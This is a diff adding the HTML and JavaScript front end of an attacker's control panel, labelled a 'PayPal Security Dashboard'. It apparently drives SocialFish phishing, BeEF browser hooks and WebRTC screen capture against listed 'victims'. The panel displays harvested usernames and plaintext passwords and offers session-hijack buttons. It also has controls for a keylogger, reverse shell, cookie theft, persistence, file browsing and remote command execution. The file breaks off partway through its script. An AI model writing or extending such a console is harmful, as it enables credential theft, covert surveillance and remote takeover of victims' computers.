@@ -1,0 +1,975 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Enhanced Live Victim Viewer - Advanced Dashboard</title>
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/tailwindcss/2.2.19/tailwind.min.css" rel="stylesheet">
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css" rel="stylesheet">
+    <style>
+        .victim-card { transition: all 0.3s ease; }
+        .victim-card:hover { transform: translateY(-2px); box-shadow: 0 10px 25px rgba(0,0,0,0.2); }
+        .risk-high { border-left: 4px solid #ef4444; background: linear-gradient(90deg, rgba(239,68,68,0.1) 0%, transparent 100%); }
+        .risk-medium { border-left: 4px solid #f59e0b; background: linear-gradient(90deg, rgba(245,158,11,0.1) 0%, transparent 100%); }
+        .risk-low { border-left: 4px solid #10b981; background: linear-gradient(90deg, rgba(16,185,129,0.1) 0%, transparent 100%); }
+        .screenshot-container { background: #1f2937; border: 1px solid #374151; }
+        .tool-active { background: #059669; padding: 4px 8px; border-radius: 4px; }
+        .tool-inactive { background: #6b7280; padding: 4px 8px; border-radius: 4px; }
+        .command-terminal { background: #111827; font-family: 'Courier New', monospace; border: 1px solid #374151; border-radius: 6px; }
+        .tool-indicator { display: inline-flex; align-items: center; justify-content: center; width: 24px; height: 24px; border-radius: 4px; font-size: 12px; }
+    </style>
+</head>
+<body class="bg-gray-900 text-white">
+    <div class="container mx-auto px-4 py-6">
+        <!-- Enhanced Header -->
+        <div class="flex justify-between items-center mb-8 p-4 bg-gray-800 rounded-lg">
+            <div>
+                <h1 class="text-3xl font-bold text-blue-400">
+                    <i class="fas fa-shield-alt mr-3"></i>Enhanced PayPal Security Dashboard
+                </h1>
+                <p class="text-gray-400">Integrated Monitoring: SocialFish + BeEF + WebRTC</p>
+            </div>
+            <div class="flex items-center space-x-4">
+                <div class="bg-gray-700 px-4 py-2 rounded-lg">
+                    <span class="text-green-400 font-mono" id="connectionStatus">
+                        <i class="fas fa-plug mr-2"></i>Connected
+                    </span>
+                </div>
+                <div class="bg-gray-700 px-4 py-2 rounded-lg">
+                    <span id="victimCount">0</span> Active Victims
+                </div>
+                <div class="flex space-x-2">
+                    <span class="tool-indicator tool-active" id="beefStatus" title="BeEF Hook Active">
+                        <i class="fas fa-hook"></i>
+                    </span>
+                    <span class="tool-indicator tool-active" id="webrtcStatus" title="WebRTC Active">
+                        <i class="fas fa-video"></i>
+                    </span>
+                    <span class="tool-indicator tool-active" id="socialfishStatus" title="SocialFish Active">
+                        <i class="fas fa-fish"></i>
+                    </span>
+                </div>
+            </div>
+        </div>
+
+        <!-- Enhanced Main Grid -->
+        <div class="grid grid-cols-1 xl:grid-cols-4 gap-6">
+            <!-- Enhanced Victim Sidebar -->
+            <div class="xl:col-span-1">
+                <!-- Victim List -->
+                <div class="bg-gray-800 rounded-lg p-6 mb-6">
+                    <div class="flex justify-between items-center mb-4">
+                        <h2 class="text-xl font-semibold">Active Victims</h2>
+                        <div class="text-sm text-gray-400" id="lastUpdate">Just now</div>
+                    </div>
+                    <div class="space-y-3" id="victimList">
+                        <!-- Enhanced victim cards will be populated here -->
+                    </div>
+                </div>
+
+                <!-- Enhanced Quick Actions -->
+                <div class="bg-gray-800 rounded-lg p-6 mb-6">
+                    <h2 class="text-xl font-semibold mb-4">Enhanced Actions</h2>
+                    <div class="grid grid-cols-2 gap-3">
+                        <button class="bg-blue-600 hover:bg-blue-700 px-3 py-3 rounded-lg transition flex items-center justify-center" 
+                                onclick="enhancedActions.takeScreenshot()">
+                            <i class="fas fa-camera mr-2"></i>Screenshot
+                        </button>
+                        <button class="bg-green-600 hover:bg-green-700 px-3 py-3 rounded-lg transition flex items-center justify-center"
+                                onclick="enhancedActions.startKeylogger()">
+                            <i class="fas fa-keyboard mr-2"></i>Keylogger
+                        </button>
+                        <button class="bg-purple-600 hover:bg-purple-700 px-3 py-3 rounded-lg transition flex items-center justify-center"
+                                onclick="enhancedActions.exploreFiles()">
+                            <i class="fas fa-folder mr-2"></i>Files
+                        </button>
+                        <button class="bg-red-600 hover:bg-red-700 px-3 py-3 rounded-lg transition flex items-center justify-center"
+                                onclick="enhancedActions.reverseShell()">
+                            <i class="fas fa-terminal mr-2"></i>Shell
+                        </button>
+                        <button class="bg-yellow-600 hover:bg-yellow-700 px-3 py-3 rounded-lg transition flex items-center justify-center"
+                                onclick="enhancedActions.beefExploit()">
+                            <i class="fas fa-bug mr-2"></i>BeEF Exploit
+                        </button>
+                        <button class="bg-indigo-600 hover:bg-indigo-700 px-3 py-3 rounded-lg transition flex items-center justify-center"
+                                onclick="enhancedActions.socialEngineering()">
+                            <i class="fas fa-brain mr-2"></i>Social Engineering
+                        </button>
+                    </div>
+                </div>
+
+                <!-- Enhanced Tool Status -->
+                <div class="bg-gray-800 rounded-lg p-6">
+                    <h2 class="text-xl font-semibold mb-4">Tool Integration Status</h2>
+                    <div class="space-y-3">
+                        <div class="flex justify-between items-center">
+                            <span class="flex items-center">
+                                <i class="fas fa-fish text-blue-400 mr-2"></i>
+                                SocialFish
+                            </span>
+                            <span class="text-green-400" id="socialfishStats">0 sessions</span>
+                        </div>
+                        <div class="flex justify-between items-center">
+                            <span class="flex items-center">
+                                <i class="fas fa-hook text-green-400 mr-2"></i>
+                                BeEF Hooks
+                            </span>
+                            <span class="text-green-400" id="beefStats">0 active</span>
+                        </div>
+                        <div class="flex justify-between items-center">
+                            <span class="flex items-center">
+                                <i class="fas fa-video text-purple-400 mr-2"></i>
+                                WebRTC Streams
+                            </span>
+                            <span class="text-green-400" id="webrtcStats">0 streams</span>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Enhanced Main Viewer -->
+            <div class="xl:col-span-3">
+                <!-- Selected Victim Enhanced Info -->
+                <div class="bg-gray-800 rounded-lg p-6 mb-6" id="selectedVictimInfo" style="display: none;">
+                    <div class="flex justify-between items-start mb-4">
+                        <div>
+                            <h2 class="text-2xl font-bold" id="victimName">Loading...</h2>
+                            <p class="text-gray-400" id="victimDetails">Details loading...</p>
+                            <div class="flex space-x-2 mt-2" id="victimTags">
+                                <!-- Tags will be populated dynamically -->
+                            </div>
+                        </div>
+                        <div class="flex space-x-2">
+                            <button class="bg-yellow-600 hover:bg-yellow-700 px-4 py-2 rounded transition flex items-center"
+                                    onclick="enhancedActions.refreshVictimData()">
+                                <i class="fas fa-sync-alt mr-2"></i>Refresh
+                            </button>
+                            <button class="bg-red-600 hover:bg-red-700 px-4 py-2 rounded transition flex items-center"
+                                    onclick="enhancedActions.disconnectVictim()">
+                                <i class="fas fa-power-off mr-2"></i>Disconnect
+                            </button>
+                        </div>
+                    </div>
+
+                    <!-- Enhanced Victim Tabs -->
+                    <div class="border-b border-gray-700 mb-4">
+                        <nav class="flex space-x-8">
+                            <button class="tab-button py-2 px-1 border-b-2 border-blue-500 text-blue-400" 
+                                    data-tab="overview">
+                                <i class="fas fa-info-circle mr-2"></i>Overview
+                            </button>
+                            <button class="tab-button py-2 px-1 border-b-2 border-transparent text-gray-400 hover:text-white" 
+                                    data-tab="screenshots">
+                                <i class="fas fa-camera mr-2"></i>Screenshots
+                            </button>
+                            <button class="tab-button py-2 px-1 border-b-2 border-transparent text-gray-400 hover:text-white" 
+                                    data-tab="credentials">
+                                <i class="fas fa-key mr-2"></i>Credentials
+                            </button>
+                            <button class="tab-button py-2 px-1 border-b-2 border-transparent text-gray-400 hover:text-white" 
+                                    data-tab="sessions">
+                                <i class="fas fa-cookie mr-2"></i>Sessions
+                            </button>
+                            <button class="tab-button py-2 px-1 border-b-2 border-transparent text-gray-400 hover:text-white" 
+                                    data-tab="beef">
+                                <i class="fas fa-bug mr-2"></i>BeEF Control
+                            </button>
+                            <button class="tab-button py-2 px-1 border-b-2 border-transparent text-gray-400 hover:text-white" 
+                                    data-tab="commands">
+                                <i class="fas fa-terminal mr-2"></i>Commands
+                            </button>
+                        </nav>
+                    </div>
+
+                    <!-- Enhanced Tab Content -->
+                    <div id="tabContent">
+                        <!-- Content will be loaded dynamically -->
+                    </div>
+                </div>
+
+                <!-- Enhanced Screenshot Viewer -->
+                <div class="bg-gray-800 rounded-lg p-6 screenshot-container mb-6" id="screenshotViewer" style="display: none;">
+                    <div class="flex justify-between items-center mb-4">
+                        <h3 class="text-xl font-semibold">
+                            <i class="fas fa-desktop mr-2"></i>Live Screen Capture
+                        </h3>
+                        <div class="flex space-x-2">
+                            <button class="bg-gray-700 hover:bg-gray-600 px-3 py-1 rounded" onclick="enhancedActions.zoomIn()">
+                                <i class="fas fa-search-plus"></i>
+                            </button>
+                            <button class="bg-gray-700 hover:bg-gray-600 px-3 py-1 rounded" onclick="enhancedActions.zoomOut()">
+                                <i class="fas fa-search-minus"></i>
+                            </button>
+                            <button class="bg-gray-700 hover:bg-gray-600 px-3 py-1 rounded" onclick="enhancedActions.takeScreenshot()">
+                                <i class="fas fa-camera"></i>
+                            </button>
+                            <button class="bg-blue-600 hover:bg-blue-700 px-3 py-1 rounded" onclick="enhancedActions.startVideo()">
+                                <i class="fas fa-video"></i>
+                            </button>
+                        </div>
+                    </div>
+                    <div class="screenshot-content bg-black rounded-lg p-4 flex justify-center items-center" style="min-height: 400px;">
+                        <img id="liveScreenshot" src="" alt="Live Screenshot" class="max-w-full max-h-96 rounded-lg" style="display: none;">
+                        <div id="screenshotPlaceholder" class="text-gray-500 text-center">
+                            <i class="fas fa-desktop text-4xl mb-2"></i>
+                            <p>No screenshot available</p>
+                            <button class="mt-2 bg-blue-600 hover:bg-blue-700 px-4 py-2 rounded transition" 
+                                    onclick="enhancedActions.takeScreenshot()">
+                                Capture Screenshot
+                            </button>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- Enhanced Welcome Message -->
+                <div class="bg-gray-800 rounded-lg p-8 text-center" id="welcomeMessage">
+                    <i class="fas fa-users text-6xl text-gray-600 mb-4"></i>
+                    <h3 class="text-2xl font-semibold mb-2">Enhanced Monitoring Dashboard</h3>
+                    <p class="text-gray-400 mb-4">Integrated SocialFish, BeEF, and WebRTC for comprehensive victim monitoring</p>
+                    <div class="grid grid-cols-1 md:grid-cols-3 gap-4 max-w-4xl mx-auto">
+                        <div class="bg-gray-700 rounded-lg p-4 text-left">
+                            <h4 class="font-semibold mb-2 text-blue-400">
+                                <i class="fas fa-fish mr-2"></i>SocialFish
+                            </h4>
+                            <ul class="text-sm text-gray-300 space-y-1">
+                                <li>• Multi-stage phishing</li>
+                                <li>• Credential harvesting</li>
+                                <li>• Behavioral analytics</li>
+                                <li>• Session hijacking</li>
+                            </ul>
+                        </div>
+                        <div class="bg-gray-700 rounded-lg p-4 text-left">
+                            <h4 class="font-semibold mb-2 text-green-400">
+                                <i class="fas fa-bug mr-2"></i>BeEF Framework
+                            </h4>
+                            <ul class="text-sm text-gray-300 space-y-1">
+                                <li>• Browser exploitation</li>
+                                <li>• Persistence mechanisms</li>
+                                <li>• Network reconnaissance</li>
+                                <li>• Real-time control</li>
+                            </ul>
+                        </div>
+                        <div class="bg-gray-700 rounded-lg p-4 text-left">
+                            <h4 class="font-semibold mb-2 text-purple-400">
+                                <i class="fas fa-video mr-2"></i>WebRTC Capture
+                            </h4>
+                            <ul class="text-sm text-gray-300 space-y-1">
+                                <li>• Live screen recording</li>
+                                <li>• Motion detection</li>
+                                <li>• Content analysis</li>
+                                <li>• Stealth operation</li>
+                            </ul>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Enhanced JavaScript -->
+    <script src="/socket.io/socket.io.js"></script>
+    <script>
+        class EnhancedLiveViewer {
+            constructor() {
+                this.socket = io();
+                this.selectedVictim = null;
+                this.victims = new Map();
+                this.toolStatus = {
+                    socialfish: { active: false, sessions: 0 },
+                    beef: { active: false, hooks: 0 },
+                    webrtc: { active: false, streams: 0 }
+                };
+                this.initializeEnhancedSocket();
+                this.initializeEnhancedTabs();
+                this.startEnhancedUpdates();
+            }
+
+            initializeEnhancedSocket() {
+                this.socket.on('connect', () => {
+                    document.getElementById('connectionStatus').innerHTML = '<i class="fas fa-plug mr-2"></i>Connected';
+                    document.getElementById('connectionStatus').className = 'text-green-400 font-mono';
+                });
+
+                this.socket.on('disconnect', () => {
+                    document.getElementById('connectionStatus').innerHTML = '<i class="fas fa-plug mr-2"></i>Disconnected';
+                    document.getElementById('connectionStatus').className = 'text-red-400 font-mono';
+                });
+
+                // Enhanced SocialFish events
+                this.socket.on('socialfish_session_start', (data) => {
+                    this.handleSocialFishSession(data);
+                });
+
+                this.socket.on('socialfish_credentials', (data) => {
+                    this.handleSocialFishCredentials(data);
+                });
+
+                // Enhanced BeEF events
+                this.socket.on('beef_hook_registered', (data) => {
+                    this.handleBeEFHook(data);
+                });
+
+                this.socket.on('beef_command_result', (data) => {
+                    this.handleBeEFCommandResult(data);
+                });
+
+                // Enhanced WebRTC events
+                this.socket.on('webrtc_screenshot', (data) => {
+                    this.handleWebRTCScreenshot(data);
+                });
+
+                this.socket.on('webrtc_stream_start', (data) => {
+                    this.handleWebRTCStream(data);
+                });
+
+                // Enhanced victim management
+                this.socket.on('enhanced_victim_connected', (data) => {
+                    this.addEnhancedVictim(data);
+                });
+
+                this.socket.on('enhanced_victim_updated', (data) => {
+                    this.updateEnhancedVictim(data);
+                });
+
+                this.socket.on('tool_status_update', (data) => {
+                    this.updateToolStatus(data);
+                });
+
+                // Command execution results
+                this.socket.on('command_output', (data) => {
+                    this.handleCommandOutput(data);
+                });
+
+                this.socket.on('victim_disconnected', (data) => {
+                    this.handleVictimDisconnection(data);
+                });
+            }
+
+            addEnhancedVictim(victimData) {
+                this.victims.set(victimData.victimId, victimData);
+                this.updateEnhancedVictimList();
+                this.updateToolStatistics();
+            }
+
+            updateEnhancedVictimList() {
+                const victimList = document.getElementById('victimList');
+                const victimCount = document.getElementById('victimCount');
+                
+                victimCount.textContent = this.victims.size;
+                victimList.innerHTML = '';
+
+                this.victims.forEach((victim, victimId) => {
+                    const riskClass = this.getEnhancedRiskClass(victim.riskScore);
+                    const card = document.createElement('div');
+                    card.className = `victim-card bg-gray-700 rounded-lg p-4 cursor-pointer ${riskClass}`;
+                    card.onclick = () => this.selectEnhancedVictim(victimId);
+                    
+                    // Enhanced victim card with tool indicators
+                    card.innerHTML = `
+                        <div class="flex justify-between items-start">
+                            <div class="flex-1">
+                                <h3 class="font-semibold">${victim.hostname}</h3>
+                                <p class="text-sm text-gray-400">${victim.username} • ${victim.ipAddress}</p>
+                                <p class="text-xs text-gray-500">${victim.os} • ${victim.deviceType || 'Unknown'}</p>
+                            </div>
+                            <div class="text-right">
+                                <span class="inline-block w-3 h-3 rounded-full ${victim.status === 'active' ? 'bg-green-500' : 'bg-red-500'}"></span>
+                                <div class="text-xs text-gray-400 mt-1">${this.formatTime(victim.lastSeen)}</div>
+                            </div>
+                        </div>
+                        <div class="mt-2 flex justify-between items-center">
+                            <span class="bg-gray-600 px-2 py-1 rounded text-xs">Risk: ${Math.round(victim.riskScore * 100)}%</span>
+                            <div class="flex space-x-1">
+                                ${victim.tools?.socialfish ? '<span class="tool-indicator tool-active" title="SocialFish"><i class="fas fa-fish text-xs"></i></span>' : ''}
+                                ${victim.tools?.beef ? '<span class="tool-indicator tool-active" title="BeEF"><i class="fas fa-bug text-xs"></i></span>' : ''}
+                                ${victim.tools?.webrtc ? '<span class="tool-indicator tool-active" title="WebRTC"><i class="fas fa-video text-xs"></i></span>' : ''}
+                            </div>
+                        </div>
+                    `;
+                    
+                    victimList.appendChild(card);
+                });
+            }
+
+            selectEnhancedVictim(victimId) {
+                this.selectedVictim = victimId;
+                const victim = this.victims.get(victimId);
+                
+                document.getElementById('welcomeMessage').style.display = 'none';
+                document.getElementById('selectedVictimInfo').style.display = 'block';
+                document.getElementById('screenshotViewer').style.display = 'block';
+                
+                this.updateSelectedVictimInfo(victim);
+                this.loadEnhancedTabContent('overview');
+                
+                // Auto-start enhanced monitoring
+                this.startEnhancedMonitoring(victimId);
+            }
+
+            updateSelectedVictimInfo(victim) {
+                document.getElementById('victimName').textContent = victim.hostname;
+                document.getElementById('victimDetails').textContent = 
+                    `${victim.username}@${victim.ipAddress} • ${victim.os} • ${victim.antivirus || 'No AV detected'}`;
+                
+                // Update victim tags
+                const tagsContainer = document.getElementById('victimTags');
+                tagsContainer.innerHTML = '';
+                
+                if (victim.tags) {
+                    victim.tags.forEach(tag => {
+                        const tagElement = document.createElement('span');
+                        tagElement.className = 'bg-blue-600 text-white px-2 py-1 rounded text-xs';
+                        tagElement.textContent = tag;
+                        tagsContainer.appendChild(tagElement);
+                    });
+                }
+            }
+
+            handleSocialFishSession(sessionData) {
+                this.toolStatus.socialfish.sessions++;
+                this.updateToolStatistics();
+                
+                if (this.selectedVictim === sessionData.victimId) {
+                    this.loadEnhancedTabContent('credentials');
+                }
+            }
+
+            handleSocialFishCredentials(credentialData) {
+                if (this.selectedVictim === credentialData.victimId) {
+                    this.loadEnhancedTabContent('credentials');
+                }
+            }
+
+            handleBeEFHook(hookData) {
+                this.toolStatus.beef.hooks++;
+                this.updateToolStatistics();
+                
+                // Update victim tools status
+                const victim = this.victims.get(hookData.victimId);
+                if (victim) {
+                    victim.tools = victim.tools || {};
+                    victim.tools.beef = true;
+                    this.updateEnhancedVictimList();
+                }
+            }
+
+            handleBeEFCommandResult(data) {
+                if (data.victimId === this.selectedVictim) {
+                    const results = document.getElementById('beefResults');
+                    if (results) {
+                        results.innerHTML = `<div class="text-green-400">Command: ${data.command}</div>
+                                            <div class="text-white mt-2">${data.result}</div>`;
+                    }
+                }
+            }
+
+            handleWebRTCScreenshot(screenshotData) {
+                if (screenshotData.victimId === this.selectedVictim) {
+                    const img = document.getElementById('liveScreenshot');
+                    const placeholder = document.getElementById('screenshotPlaceholder');
+                    
+                    img.src = screenshotData.image;
+                    img.style.display = 'block';
+                    placeholder.style.display = 'none';
+                }
+            }
+
+            handleWebRTCStream(streamData) {
+                // Handle video stream initialization
+                console.log('WebRTC stream started:', streamData);
+            }
+
+            handleCommandOutput(data) {
+                if (data.victimId === this.selectedVictim) {
+                    const output = document.getElementById('commandOutput');
+                    if (output) {
+                        output.innerHTML += `<div class="text-white">${data.output}</div>`;
+                        output.scrollTop = output.scrollHeight;
+                    }
+                }
+            }
+
+            handleVictimDisconnection(data) {
+                if (data.victimId === this.selectedVictim) {
+                    this.selectedVictim = null;
+                    document.getElementById('selectedVictimInfo').style.display = 'none';
+                    document.getElementById('screenshotViewer').style.display = 'none';
+                    document.getElementById('welcomeMessage').style.display = 'block';
+                    alert(`Victim ${data.victimId} has disconnected`);
+                }
+                this.victims.delete(data.victimId);
+                this.updateEnhancedVictimList();
+            }
+
+            updateToolStatus(statusData) {
+                this.toolStatus = { ...this.toolStatus, ...statusData };
+                this.updateToolStatistics();
+            }
+
+            updateToolStatistics() {
+                document.getElementById('socialfishStats').textContent = 
+                    `${this.toolStatus.socialfish.sessions} sessions`;
+                document.getElementById('beefStats').textContent = 
+                    `${this.toolStatus.beef.hooks} active`;
+                document.getElementById('webrtcStats').textContent = 
+                    `${this.toolStatus.webrtc.streams} streams`;
+            }
+
+            loadEnhancedTabContent(tab) {
+                const content = document.getElementById('tabContent');
+                
+                switch(tab) {
+                    case 'overview':
+                        content.innerHTML = this.getEnhancedOverviewContent();
+                        break;
+                    case 'screenshots':
+                        content.innerHTML = this.getEnhancedScreenshotsContent();
+                        break;
+                    case 'credentials':
+                        content.innerHTML = this.getEnhancedCredentialsContent();
+                        break;
+                    case 'beef':
+                        content.innerHTML = this.getEnhancedBeEFContent();
+                        break;
+                    case 'commands':
+                        content.innerHTML = this.getEnhancedCommandsContent();
+                        break;
+                    case 'sessions':
+                        content.innerHTML = this.getEnhancedSessionsContent();
+                        break;
+                    default:
+                        content.innerHTML = '<div class="text-center text-gray-400 py-8">Select a tab to view content</div>';
+                }
+            }
+
+            getEnhancedOverviewContent() {
+                const victim = this.victims.get(this.selectedVictim);
+                if (!victim) return '<div class="text-center text-gray-400 py-8">No victim selected</div>';
+                
+                return `
+                    <div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-4">
+                        <div class="bg-gray-700 p-4 rounded-lg">
+                            <h4 class="font-semibold mb-2 text-blue-400">System Information</h4>
+                            <div class="space-y-1 text-sm">
+                                <div class="flex justify-between"><span>OS:</span><span>${victim.os}</span></div>
+                                <div class="flex justify-between"><span>Architecture:</span><span>${victim.arch}</span></div>
+                                <div class="flex justify-between"><span>Hostname:</span><span>${victim.hostname}</span></div>
+                                <div class="flex justify-between"><span>Username:</span><span>${victim.username}</span></div>
+                            </div>
+                        </div>
+                        <div class="bg-gray-700 p-4 rounded-lg">
+                            <h4 class="font-semibold mb-2 text-green-400">Enhanced Tools</h4>
+                            <div class="space-y-1 text-sm">
+                                <div class="flex justify-between"><span>SocialFish:</span><span class="${victim.tools?.socialfish ? 'text-green-400' : 'text-red-400'}">${victim.tools?.socialfish ? 'Active' : 'Inactive'}</span></div>
+                                <div class="flex justify-between"><span>BeEF Hook:</span><span class="${victim.tools?.beef ? 'text-green-400' : 'text-red-400'}">${victim.tools?.beef ? 'Active' : 'Inactive'}</span></div>
+                                <div class="flex justify-between"><span>WebRTC:</span><span class="${victim.tools?.webrtc ? 'text-green-400' : 'text-red-400'}">${victim.tools?.webrtc ? 'Active' : 'Inactive'}</span></div>
+                                <div class="flex justify-between"><span>Risk Score:</span><span>${Math.round(victim.riskScore * 100)}%</span></div>
+                            </div>
+                        </div>
+                        <div class="bg-gray-700 p-4 rounded-lg">
+                            <h4 class="font-semibold mb-2 text-purple-400">Data Collected</h4>
+                            <div class="space-y-1 text-sm">
+                                <div class="flex justify-between"><span>Credentials:</span><span>${victim.dataCollected?.credentials || 0}</span></div>
+                                <div class="flex justify-between"><span>Sessions:</span><span>${victim.dataCollected?.sessions || 0}</span></div>
+                                <div class="flex justify-between"><span>Screenshots:</span><span>${victim.dataCollected?.screenshots || 0}</span></div>
+                                <div class="flex justify-between"><span>Files:</span><span>${victim.dataCollected?.files || 0}</span></div>
+                            </div>
+                        </div>
+                    </div>
+                `;
+            }
+
+            getEnhancedBeEFContent() {
+                return `
+                    <div class="space-y-4">
+                        <div class="bg-gray-700 p-4 rounded-lg">
+                            <h4 class="font-semibold mb-2">BeEF Browser Control</h4>
+                            <div class="grid grid-cols-2 md:grid-cols-4 gap-2">
+                                <button class="bg-blue-600 hover:bg-blue-700 p-2 rounded text-sm" onclick="enhancedActions.beefCommand('browser_info')">
+                                    Browser Info
+                                </button>
+                                <button class="bg-green-600 hover:bg-green-700 p-2 rounded text-sm" onclick="enhancedActions.beefCommand('get_cookies')">
+                                    Get Cookies
+                                </button>
+                                <button class="bg-purple-600 hover:bg-purple-700 p-2 rounded text-sm" onclick="enhancedActions.beefCommand('hook_persistence')">
+                                    Persistence
+                                </button>
+                                <button class="bg-red-600 hover:bg-red-700 p-2 rounded text-sm" onclick="enhancedActions.beefCommand('network_scan')">
+                                    Network Scan
+                                </button>
+                                <button class="bg-yellow-600 hover:bg-yellow-700 p-2 rounded text-sm" onclick="enhancedActions.beefCommand('social_media')">
+                                    Social Media
+                                </button>
+                                <button class="bg-indigo-600 hover:bg-indigo-700 p-2 rounded text-sm" onclick="enhancedActions.beefCommand('file_explorer')">
+                                    File Explorer
+                                </button>
+                                <button class="bg-pink-600 hover:bg-pink-700 p-2 rounded text-sm" onclick="enhancedActions.beefCommand('keylogger')">
+                                    Keylogger
+                                </button>
+                                <button class="bg-teal-600 hover:bg-teal-700 p-2 rounded text-sm" onclick="enhancedActions.beefCommand('reverse_shell')">
+                                    Reverse Shell
+                                </button>
+                            </div>
+                        </div>
+                        
+                        <div class="bg-gray-700 p-4 rounded-lg">
+                            <h4 class="font-semibold mb-2">BeEF Command Results</h4>
+                            <div id="beefResults" class="command-terminal h-48 overflow-y-auto p-3 text-sm">
+                                <div class="text-gray-400">No command results yet. Execute a command to see output here.</div>
+                            </div>
+                        </div>
+                    </div>
+                `;
+            }
+
+            getEnhancedCredentialsContent() {
+                const victim = this.victims.get(this.selectedVictim);
+                const credentials = victim?.credentials || [];
+                
+                return `
+                    <div class="space-y-4">
+                        <div class="bg-gray-700 p-4 rounded-lg">
+                            <h4 class="font-semibold mb-2">Captured Credentials</h4>
+                            ${credentials.length > 0 ? `
+                                <div class="space-y-2">
+                                    ${credentials.map(cred => `
+                                        <div class="bg-gray-600 p-3 rounded">
+                                            <div class="flex justify-between items-center">
+                                                <div>
+                                                    <strong class="text-blue-300">${cred.service || 'Unknown'}</strong>
+                                                    <div class="text-sm">${cred.username || 'No username'}</div>
+                                                </div>
+                                                <div class="text-right">
+                                                    <span class="text-xs ${cred.valid ? 'text-green-400' : 'text-red-400'}">
+                                                        ${cred.valid ? 'Valid' : 'Invalid'}
+                                                    </span>
+                                                    <div class="text-xs text-gray-400">${new Date(cred.timestamp).toLocaleString()}</div>
+                                                </div>
+                                            </div>
+                                            ${cred.password ? `<div class="mt-2 text-sm font-mono bg-gray-800 p-2 rounded">${cred.password}</div>` : ''}
+                                        </div>
+                                    `).join('')}
+                                </div>
+                            ` : `
+                                <div class="text-center text-gray-400 py-8">
+                                    <i class="fas fa-key text-4xl mb-2"></i>
+                                    <p>No credentials captured yet</p>
+                                </div>
+                            `}
+                        </div>
+                    </div>
+                `;
+            }
+
+            getEnhancedScreenshotsContent() {
+                const victim = this.victims.get(this.selectedVictim);
+                const screenshots = victim?.screenshots || [];
+                
+                return `
+                    <div class="space-y-4">
+                        <div class="bg-gray-700 p-4 rounded-lg">
+                            <h4 class="font-semibold mb-2">Captured Screenshots</h4>
+                            <div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-4">
+                                ${screenshots.length > 0 ? screenshots.map(ss => `
+                                    <div class="bg-gray-600 rounded-lg overflow-hidden">
+                                        <img src="${ss.image}" alt="Screenshot" class="w-full h-32 object-cover cursor-pointer" onclick="enhancedActions.viewScreenshot('${ss.image}')">
+                                        <div class="p-2 text-xs">
+                                            <div>${new Date(ss.timestamp).toLocaleString()}</div>
+                                            <div class="text-gray-400">${ss.dimensions?.width}x${ss.dimensions?.height}</div>
+                                        </div>
+                                    </div>
+                                `).join('') : `
+                                    <div class="col-span-3 text-center text-gray-400 py-8">
+                                        <i class="fas fa-camera text-4xl mb-2"></i>
+                                        <p>No screenshots captured yet</p>
+                                    </div>
+                                `}
+                            </div>
+                        </div>
+                    </div>
+                `;
+            }
+
+            getEnhancedSessionsContent() {
+                const victim = this.victims.get(this.selectedVictim);
+                const sessions = victim?.sessions || [];
+                
+                return `
+                    <div class="space-y-4">
+                        <div class="bg-gray-700 p-4 rounded-lg">
+                            <h4 class="font-semibold mb-2">Active Sessions</h4>
+                            ${sessions.length > 0 ? `
+                                <div class="space-y-2">
+                                    ${sessions.map(session => `
+                                        <div class="bg-gray-600 p-3 rounded">
+                                            <div class="flex justify-between items-center">
+                                                <div>
+                                                    <strong class="text-blue-300">${session.domain}</strong>
+                                                    <div class="text-sm">${session.user || 'Unknown user'}</div>
+                                                </div>
+                                                <div class="text-right">
+                                                    <span class="text-xs ${session.valid ? 'text-green-400' : 'text-red-400'}">
+                                                        ${session.valid ? 'Valid' : 'Invalid'}
+                                                    </span>
+                                                    <div class="text-xs text-gray-400">${new Date(session.timestamp).toLocaleString()}</div>
+                                                </div>
+                                            </div>
+                                            <div class="mt-2 flex space-x-2">
+                                                <button class="bg-green-600 hover:bg-green-700 px-2 py-1 rounded text-xs" onclick="enhancedActions.hijackSession('${session.domain}')">
+                                                    Hijack
+                                                </button>
+                                                <button class="bg-blue-600 hover:bg-blue-700 px-2 py-1 rounded text-xs" onclick="enhancedActions.testSession('${session.domain}')">
+                                                    Test
+                                                </button>
+                                            </div>
+                                        </div>
+                                    `).join('')}
+                                </div>
+                            ` : `
+                                <div class="text-center text-gray-400 py-8">
+                                    <i class="fas fa-cookie text-4xl mb-2"></i>
+                                    <p>No active sessions captured yet</p>
+                                </div>
+                            `}
+                        </div>
+                    </div>
+                `;
+            }
+
+            getEnhancedCommandsContent() {
+                return `
+                    <div class="space-y-4">
+                        <div class="bg-gray-700 p-4 rounded-lg">
+                            <h4 class="font-semibold mb-2">Remote Command Execution</h4>
+                            <div class="space-y-3">
+                                <div class="flex space-x-2">
+                                    <input type="text" id="commandInput" placeholder="Enter command..." 
+                                           class="flex-1 bg-gray-600 border border-gray-500 rounded px-3 py-2 text-white">
+                                    <button onclick="enhancedActions.executeCommand()" 
+                                            class="bg-green-600 hover:bg-green-700 px-4 py-2 rounded">
+                                        Execute
+                                    </button>
+                                </div>
+                                <div class="command-terminal h-64 overflow-y-auto p-3 text-sm" id="commandOutput">
+                                    <div class="text-gray-400">Command output will appear here...</div>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                `;
+            }
+
+            startEnhancedMonitoring(victimId) {
+                // Start enhanced monitoring for selected victim
+                this.socket.emit('start_monitoring', { victimId });
+                
+                // Request current victim data
+                this.socket.emit('get_victim_data', { victimId });
+            }
+
+            formatTime(timestamp) {
+                return new Date(timestamp).toLocaleTimeString();
+            }
+
+            getEnhancedRiskClass(riskScore) {
+                if (riskScore > 0.7) return 'risk-high';
+                if (riskScore > 0.4) return 'risk-medium';
+                return 'risk-low';
+            }
+
+            initializeEnhancedTabs() {
+                document.querySelectorAll('.tab-button').forEach(button => {
+                    button.addEventListener('click', (e) => {
+                        const tab = e.target.getAttribute('data-tab');
+                        this.loadEnhancedTabContent(tab);
+                        
+                        // Update active tab styling
+                        document.querySelectorAll('.tab-button').forEach(btn => {
